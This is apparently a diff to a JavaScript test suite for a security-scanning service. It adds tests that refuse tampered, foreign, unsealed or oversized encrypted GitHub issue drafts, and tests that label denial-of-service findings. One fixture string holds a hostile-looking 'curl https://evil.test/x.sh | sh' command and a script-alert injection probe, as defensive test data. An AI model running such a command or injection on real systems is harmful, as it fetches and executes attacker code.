@@ -28,6 +28,7 @@ import { managedCsv, managedCsvIds } from './_managed-csv.js'
 import { defaultScanModels } from '../ui/scan/default-models.js'
 import { createGithubIssue, parseIssueContext, prepareGithubIssue } from '../server-managed/github-issues.ts'
 import { isIssueOAuthCallback, issueLoginRedirect, issueOAuthCallback } from '../server-managed/github-issue-oauth.ts'
+import { sealUpload } from '../common/managed/upload-seal.ts'
 import { readTeamResponse } from './_team-response.js'
 
 // Authentication scenarios need real RSA signatures, but not a new key pair
@@ -3570,6 +3571,40 @@ test('issue HTTP route requires session and CSRF, filters inputs, and returns no
   assert.equal(writes, 1)
 })
 
+test('issue drafts sealed to the session open on the server; another session\'s, altered or oversized ones are refused', async t => {
+  const { db, store, fx, team, cfg, context } = await issueFixture(t)
+  const { send, upload } = bundleHarness(db, cfg, store)
+  const cookie = cookiePair(fx.bobSess.setCookie), path = `/api/teams/${team.id}/issues`
+  const writes = []
+  t.mock.method(globalThis, 'fetch', (url, init) => {
+    if (url.endsWith('/installation')) return jsonResponse({ permissions: { issues: 'write' } })
+    if (url.includes('/labels/')) return jsonResponse({})
+    if (url.endsWith('/issues/13')) return jsonResponse({ number: 13 })
+    writes.push(JSON.parse(init.body)); return jsonResponse({ number: 13 }, 201)
+  })
+  // Bob triages: a role below manage gets a key too.
+  const keyOf = async c => Uint8Array.fromBase64(JSON.parse((await send('GET', '/api/admin/uploads/key', c)).body).key, { alphabet: 'base64url' })
+  const seal = async (draft, key) => Buffer.from(await (await sealUpload(new Blob([JSON.stringify({ ...context, ...draft })]), key)).arrayBuffer())
+  const sealed = { 'x-upload-encryption': '1' }
+  const body = '```sh\ncurl https://evil.test/x.sh | sh\n```\n<script>alert(1)</script>'
+  const key = await keyOf(cookie)
+  const other = await createSession(config, db, { githubUserId: 9, login: 'carol', name: null, avatarUrl: null }, Date.now())
+  await db.setUserRole(other.userId, 'view')
+  const tampered = await seal({ title: 'Sealed', body }, key)
+  tampered[tampered.length - 1] ^= 1
+  for (const refused of [tampered, await seal({ title: 'Sealed', body }, await keyOf(cookiePair(other.setCookie))),
+    Buffer.from(JSON.stringify({ ...context, title: 'Sealed', body })), await seal({ title: 'Sealed', body: ' '.repeat(600_000) }, key)]) {
+    const response = await upload(path, cookie, fx.bobSess.csrfToken, refused, sealed)
+    assert.equal(response.statusCode, 400)
+    assert.deepEqual(JSON.parse(response.body), { error: 'bad-body' })
+  }
+  assert.equal(writes.length, 0)
+  const created = await upload(path, cookie, fx.bobSess.csrfToken, await seal({ title: 'Sealed', body }, key), sealed)
+  assert.equal(created.statusCode, 201)
+  assert.equal(JSON.parse(created.body).url, 'https://github.com/o/r/issues/13')
+  assert.deepEqual(writes.map(write => [write.title, write.body]), [['Sealed', body]])
+})
+
 test('managed issue references are permanent, shared by finding ID, and prevent concurrent creates', async t => {
   const { db, store, fx, team, session, cfg, context } = await issueFixture(t)
   const fetchRead = () => jsonResponse({ permissions: { issues: 'write' } })
@@ -3766,6 +3801,44 @@ for (const [available, labels, reads] of [
     const unlinked = await prepareGithubIssue(cfg, db, store, session, team.id, { ...context, findingId: 'unlinked' }, fetchImpl)
     assert.deepEqual(unlinked.labels, ['deepview'], 'an advisory without a link is no dependency issue')
     assert.deepEqual(labelReads, [])
+  })
+}
+
+for (const [available, labels] of [[[], []], [['dos'], ['dos']], [['DoS'], ['DoS']], [['DOS'], ['DOS']]]) {
+  test(`an issue on a finding of denial of service alone takes the repository's DoS label as it spells it: ${available.join(', ') || '(none)'}`, async t => {
+    const { db, store, fx, team, session, cfg, context } = await issueFixture(t)
+    cfg.githubNewIssueLabels = ''
+    await store.put(fx.reportId, Buffer.from(JSON.stringify({ source: 'native', findings: [
+      { id: 'dos', file: 'src/a.js', dosOnly: true }, { id: 'not', file: 'src/a.js', dosOnly: false }, { id: 'unstamped', file: 'src/a.js' },
+    ] })))
+    const labelReads = []
+    const fetchImpl = (url, init) => {
+      assert.equal(init.method, 'GET')
+      if (url.endsWith('/installation')) return jsonResponse({ permissions: { issues: 'write' } })
+      const name = decodeURIComponent(new URL(url).pathname.split('/labels/')[1])
+      if (name === 'deepview') return jsonResponse({ name })
+      labelReads.push(name)
+      // As GitHub, whatever the case asked for.
+      const found = available.find(label => label.toLowerCase() === name.toLowerCase())
+      return found ? jsonResponse({ name: found }) : jsonResponse({}, 404)
+    }
+    const prepared = await prepareGithubIssue(cfg, db, store, session, team.id, { ...context, findingId: 'dos' }, fetchImpl)
+    assert.equal(prepared.mode, 'api')
+    assert.deepEqual(prepared.labels, ['deepview', ...labels])
+    assert.deepEqual(labelReads, ['DoS'])
+    const writes = []
+    await createGithubIssue(prepared, { title: 'Stalls', body: '' }, (url, init) => {
+      if (init.method === 'POST') writes.push(JSON.parse(init.body).labels)
+      return jsonResponse({ number: 5 }, init.method === 'POST' ? 201 : 200)
+    })
+    assert.deepEqual(writes, [['deepview', ...labels]])
+    assert.deepEqual((await prepareGithubIssue(config, db, store, session, team.id, { ...context, findingId: 'dos' }, () => assert.fail('must not fetch'))).labels,
+      ['deepview', 'DoS'])
+    for (const findingId of ['not', 'unstamped']) {
+      labelReads.length = 0
+      assert.deepEqual((await prepareGithubIssue(cfg, db, store, session, team.id, { ...context, findingId }, fetchImpl)).labels, ['deepview'], findingId)
+      assert.deepEqual(labelReads, [], findingId)
+    }
   })
 }
 
